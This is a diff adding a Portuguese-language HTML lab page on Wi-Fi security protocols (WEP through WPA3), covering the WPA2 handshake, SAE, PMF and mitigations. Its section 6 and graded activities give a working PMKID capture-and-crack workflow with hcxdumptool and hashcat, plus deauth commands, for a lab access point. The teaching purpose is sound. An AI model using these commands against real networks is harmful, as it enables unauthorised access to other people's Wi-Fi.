@@ -1,0 +1,195 @@
+<section id="objetivo">
+<h2>1. Objetivo do laboratório</h2>
+<p>Este laboratório analisa os protocolos de segurança Wi-Fi com foco na criptografia, nos mecanismos de autenticação e nas vulnerabilidades de cada geração. O objetivo é compreender <em>por que</em> certos ataques funcionam e como os protocolos mais recentes os mitigam.</p>
+    <h3>Comparativo geral</h3>
+    <div class="table-wrap"><table>
+      <tr><th>Protocolo</th><th>Ano</th><th>Autenticação</th><th>Criptografia</th><th>Vulnerabilidades</th></tr>
+      <tr><td>WEP</td><td>1997</td><td>Open / Shared Key</td><td>RC4 (24-bit IV)</td><td style="color:var(--red)">IV reutilizável, crack em minutos</td></tr>
+      <tr><td>WPA-TKIP</td><td>2003</td><td>PSK / 802.1X</td><td>RC4 + TKIP</td><td style="color:var(--red)">TKIP vulnerável, Chopchop attack</td></tr>
+      <tr><td>WPA2-CCMP</td><td>2004</td><td>PSK / 802.1X</td><td>AES-128 CCMP</td><td style="color:var(--amber)">Handshake offline crack, PMKID, DeAuth</td></tr>
+      <tr><td>WPA3-Personal</td><td>2018</td><td>SAE (Dragonfly)</td><td>AES-128 CCMP</td><td style="color:var(--green)">Forward secrecy, resistente a offline crack</td></tr>
+      <tr><td>WPA3-Enterprise</td><td>2018</td><td>802.1X + EAP</td><td>AES-256 GCMP</td><td style="color:var(--green)">Suite B, PMF obrigatório</td></tr>
+    </table></div>
+</section>
+
+<section id="historico">
+<h2>2. Histórico e evolução dos protocolos</h2>
+<p>A evolução dos protocolos Wi-Fi foi impulsionada pela descoberta de vulnerabilidades em cada geração anterior.</p>
+    <div class="flow">
+      <div class="flow-step">WEP (1997)</div><div class="flow-arr">→</div>
+      <div class="flow-step">WPA-TKIP (2003)</div><div class="flow-arr">→</div>
+      <div class="flow-step">WPA2-CCMP (2004)</div><div class="flow-arr">→</div>
+      <div class="flow-step">WPA2+PMF (2013)</div><div class="flow-arr">→</div>
+      <div class="flow-step">WPA3-SAE (2018)</div>
+    </div>
+    <h3>Por que o WEP falhou</h3>
+    <p>O WEP usa RC4 com vetores de inicialização (IV) de apenas 24 bits. Com tráfego suficiente, IVs se repetem e permitem recuperar a chave por análise estatística. A ferramenta <code>aircrack-ng</code> quebra WEP em menos de 5 minutos com ~50.000 IVs.</p>
+    <pre><code><span class="cm"># Demonstração: verificar protocolo de um AP</span>
+airodump-ng wlan0mon --bssid AA:BB:CC:77:88:99 -c 1
+
+<span class="cw"> BSSID              ENC   CIPHER  ESSID
+ AA:BB:CC:77:88:99  WEP          OldRouter  ← RISCO CRÍTICO</span>
+
+<span class="cm"># Calcular espaço de chaves WEP vs WPA2</span>
+<span class="cs">WEP  IV: 2^24 = 16.777.216 combinações → colisão garantida
+WPA2 PN: 2^48 → 281 trilhões de combinações → sem colisão prática</span></code></pre>
+</section>
+
+<section id="wpa2">
+<h2>3. WPA2 - 4-Way Handshake em detalhe</h2>
+<p>O WPA2-PSK deriva a PMK (Pairwise Master Key) a partir da senha e do SSID via PBKDF2-SHA1 (4096 iterações). A PTK (sessão) é derivada via PRF-512 com ANonce, SNonce, MACs do AP e do cliente.</p>
+    <h3>Hierarquia de chaves WPA2</h3>
+    <div class="table-wrap"><table>
+      <tr><th>Chave</th><th>Derivação</th><th>Papel</th></tr>
+      <tr><td>PMK</td><td>PBKDF2(passphrase, SSID, 4096, 32)</td><td>Chave mestre de 256 bits - derivada da senha</td></tr>
+      <tr><td>PTK</td><td>PRF-512(PMK, ANonce, SNonce, MACs)</td><td>Chave de sessão - única por associação</td></tr>
+      <tr><td>KCK</td><td>PTK[0:16]</td><td>Chave de confirmação - usada no MIC do handshake</td></tr>
+      <tr><td>KEK</td><td>PTK[16:32]</td><td>Chave de encriptação - protege GTK no M3</td></tr>
+      <tr><td>TK</td><td>PTK[32:48]</td><td>Chave de tráfego - encripta frames de dados</td></tr>
+      <tr><td>GTK</td><td>Gerada pelo AP</td><td>Chave de grupo - encripta broadcasts/multicasts</td></tr>
+    </table></div>
+    <h3>Sequência do 4-Way Handshake</h3>
+    <pre><code><span class="cm">AP                                        Cliente
+│                                              │
+│ ── M1: EAPOL (ANonce) ──────────────────→   │
+│    ANonce = nonce aleatório do AP            │
+│                                              │
+│    (Cliente deriva PTK = PRF(PMK,            │
+│         ANonce, SNonce, MAC_AP, MAC_Cli))    │
+│                                              │
+│ ←── M2: EAPOL (SNonce + MIC) ───────────   │
+│    SNonce = nonce aleatório do cliente       │
+│    MIC = HMAC-SHA1(KCK, M2) ← prova a PMK  │
+│                                              │
+│    (AP verifica MIC, deriva mesma PTK)       │
+│                                              │
+│ ── M3: EAPOL (GTK encriptada + MIC) ──→    │
+│    GTK encriptada com KEK                    │
+│                                              │
+│ ←── M4: EAPOL (ACK + MIC) ──────────────   │
+│    Handshake concluído - tráfego inicia      │</span></code></pre>
+    <h3>Observar handshake no Wireshark</h3>
+    <pre><code><span class="cm"># Filtro para os 4 frames EAPOL</span>
+eapol
+
+<span class="cm"># Inspecionar MIC do M2 - campo crítico para crack offline</span>
+<span class="cm"># Expandir: EAPOL → Key Information → Key MIC</span>
+
+<span class="cm"># Verificar se handshake completo (4 mensagens)</span>
+tshark -r captura.pcap -Y "eapol" -T fields   -e frame.number -e eapol.keydes.key_info | wc -l
+<span class="cs">4   ← 4 mensagens EAPOL capturadas</span></code></pre>
+</section>
+
+<section id="wpa3">
+<h2>4. WPA3 - SAE e Dragonfly Key Exchange</h2>
+<p>O WPA3-Personal substitui o handshake PSK pelo protocolo <strong>SAE (Simultaneous Authentication of Equals)</strong>, baseado no Dragonfly Key Exchange. O SAE provê <strong>Perfect Forward Secrecy</strong>: mesmo com a senha, não é possível decriptar capturas antigas.</p>
+    <h3>Diferenças fundamentais WPA2 vs WPA3</h3>
+    <div class="table-wrap"><table>
+      <tr><th>Aspecto</th><th>WPA2-PSK</th><th>WPA3-SAE</th></tr>
+      <tr><td>Autenticação</td><td>Baseada em PMK derivada da senha</td><td>Prova de conhecimento zero (DH + senha)</td></tr>
+      <tr><td>Forward Secrecy</td><td>Não - captura + senha = decriptação total</td><td>Sim - chave de sessão não derivável da senha</td></tr>
+      <tr><td>Offline crack</td><td>Possível com handshake + dicionário</td><td>Inviável - SAE protege contra ataques offline</td></tr>
+      <tr><td>PMF</td><td>Opcional (desde 802.11w-2009)</td><td>Obrigatório</td></tr>
+      <tr><td>Transition Mode</td><td>-</td><td>WPA3-SAE/WPA2 simultâneo para compatibilidade</td></tr>
+    </table></div>
+    <h3>Verificar WPA3 em captura</h3>
+    <pre><code><span class="cm"># Identificar APs com WPA3 (AKM Suite = SAE)</span>
+tshark -r captura.pcap -Y "wlan.fc.type_subtype==8"   -T fields -e wlan.ssid -e wlan.rsn.akms.type | grep -E "^.+\s+8$"
+
+<span class="cm"># AKM type 8 = SAE (WPA3-Personal)
+# AKM type 2 = PSK (WPA2-Personal)
+# AKM type 1 = 802.1X (Enterprise)</span>
+
+<span class="cm"># Verificar se PMF está obrigatório no AP</span>
+<span class="cm"># Campo RSN Capabilities: bit 6 (MFPR) = 1 → obrigatório</span>
+tshark -r captura.pcap -Y "wlan.fc.type_subtype==8"   -T fields -e wlan.ssid -e wlan.rsn.capabilities.mfpr
+
+<span class="cs">LabNet3    1    ← PMF obrigatório (WPA3)</span>
+<span class="cs">LabNet2    0    ← PMF opcional (WPA2)</span></code></pre>
+</section>
+
+<section id="pmf">
+<h2>5. PMF - Protected Management Frames (802.11w)</h2>
+<p>O PMF protege frames de gerenciamento (Deauthentication, Disassociation) contra falsificação. Sem PMF, qualquer um pode enviar frames de desautenticação forjados - base dos ataques DeAuth.</p>
+    <pre><code><span class="cm"># Verificar suporte a PMF no adaptador</span>
+iw list | grep -A5 "Device supports"
+<span class="cs">Device supports: AP, station, IBSS, monitor, P2P-GO, P2P-client
+                 HT, VHT, MFP (802.11w)</span>
+
+<span class="cm"># Ativar PMF no hostapd (Access Point)</span>
+<span class="cm"># /etc/hostapd/hostapd.conf</span>
+<span class="cv">ieee80211w=2</span>   <span class="cm"># 0=desabilitado 1=opcional 2=obrigatório</span>
+
+<span class="cm"># Efeito do PMF sobre o ataque DeAuth</span>
+<span class="cm"># Sem PMF: aireplay-ng -0 5 ... → cliente desconecta imediatamente</span>
+<span class="cm"># Com PMF: aireplay-ng -0 5 ... → cliente ignora o frame falsificado</span>
+<span class="cw">send_deauth: error: No response from AP - PMF ativo, ataque bloqueado</span></code></pre>
+</section>
+
+<section id="pmkid">
+<h2>6. Ataque PMKID - captura sem cliente associado</h2>
+<p>O PMKID é um identificador derivado da PMK presente no frame EAPOL M1. Diferente do 4-Way Handshake, ele pode ser capturado <strong>sem aguardar nenhum cliente se conectar</strong>, enviando apenas um Request de associação ao AP.</p>
+    <pre><code><span class="cm"># Instalação do hcxdumptool e hcxtools</span>
+apt install -y hcxdumptool hcxtools hashcat
+
+<span class="cm"># Capturar PMKID - solicita associação ao AP (ativo, envia 1 frame)</span>
+hcxdumptool -i wlan0mon -o pmkid.pcapng   --enable_status=1 --filterlist_ap=bssid.txt
+
+<span class="cm"># Converter para formato hashcat</span>
+hcxpcapngtool -o hash.hc22000 pmkid.pcapng
+
+<span class="cm"># Verificar hash capturado</span>
+cat hash.hc22000
+<span class="cs">WPA*02*4d4fe7aac3a2...ef12*aabbcc112233*ddeeff001122*4c6162574946692d4c6162:...</span>
+
+<span class="cm"># Crackear com hashcat + dicionário</span>
+hashcat -m 22000 hash.hc22000 /usr/share/wordlists/rockyou.txt
+<span class="cs">4d4fe7aac3a2...ef12:ddeeff001122:aabbcc112233:LabWifi:senha123</span>
+
+<span class="cm"># PMKID = HMAC-SHA1-128(PMK, "PMK Name" || AP_MAC || STA_MAC)</span>
+<span class="cm"># Derivado da PMK → vulnerável se a senha estiver em wordlist</span></code></pre>
+
+    <h3>Mitigação do ataque PMKID</h3>
+    <ul class="check">
+      <li><span class="ok">✓</span><span>Usar senha com <strong>16+ caracteres</strong> gerados aleatoriamente - torna o dicionário inviável</span></li>
+      <li><span class="ok">✓</span><span>Migrar para <strong>WPA3-SAE</strong> - o SAE não usa PMK derivada da senha diretamente</span></li>
+      <li><span class="ok">✓</span><span>Habilitar <strong>PMF obrigatório</strong> (ieee80211w=2) para proteção adicional</span></li>
+    </ul>
+</section>
+
+<section id="atividades">
+<h2>7. Atividades avaliativas</h2>
+<ul class="check">
+      <li><span class="ok">①</span><span>Configure o AP de laboratório com WPA2-CCMP. Capture o handshake de 4 vias no Wireshark e identifique cada um dos 4 frames EAPOL, descrevendo o conteúdo de ANonce, SNonce e MIC.</span></li>
+      <li><span class="ok">②</span><span>Use tshark para extrair o tipo de AKM Suite de todos os APs capturados. Classifique-os por protocolo (WEP, WPA, WPA2-PSK, WPA2-Enterprise, WPA3-SAE).</span></li>
+      <li><span class="ok">③</span><span>Explique com suas palavras por que o WPA3-SAE elimina o ataque de crack offline de handshake. O que é Perfect Forward Secrecy e como o Dragonfly o implementa?</span></li>
+      <li><span class="ok">④</span><span>Execute o ataque PMKID com hcxdumptool no AP de laboratório (WPA2). Converta para hc22000 e tente recuperar a senha com o wordlist rockyou.txt. Documente o tempo de recuperação.</span></li>
+      <li><span class="ok">⑤</span><span>Configure o AP com PMF obrigatório (ieee80211w=2). Tente executar um ataque de desautenticação e documente o resultado. Compare com o comportamento sem PMF.</span></li>
+    </ul>
+    <div class="link-grid">
+      <div class="link-card">
+        <div class="lc-label">Lab Anterior</div>
+        <div class="lc-title">Lab 02 - Captura Wireshark</div>
+        <div class="lc-desc">Captura e análise de frames 802.11 e EAPOL.</div>
+        <a class="lc-link" href="lab02-captura.html">← Voltar</a>
+      </div>
+      <div class="link-card">
+        <div class="lc-label">Próximo Lab</div>
+        <div class="lc-title">Lab 04 - Ataques e Defesa</div>
+        <div class="lc-desc">DeAuth, Evil Twin, WPS e contramedidas práticas.</div>
+        <a class="lc-link" href="lab04-ataques.html">Avançar →</a>
+      </div>
+      <div class="link-card">
+        <div class="lc-label">RFC</div>
+        <div class="lc-title">IEEE 802.11i (WPA2)</div>
+        <div class="lc-desc">Especificação do amendment de segurança RSN/WPA2.</div>
+        <a class="lc-link" href="https://standards.ieee.org/ieee/802.11i/3127/" target="_blank">ieee.org ↗</a>
+      </div>
+      <div class="link-card">
+        <div class="lc-label">Índice</div>
+        <div class="lc-title">Todos os laboratórios</div>
+        <div class="lc-desc">Retornar à página inicial da série.</div>
+        <a class="lc-link" href="index.html">← Índice</a>
+      </div>
+    </div>
+</section>
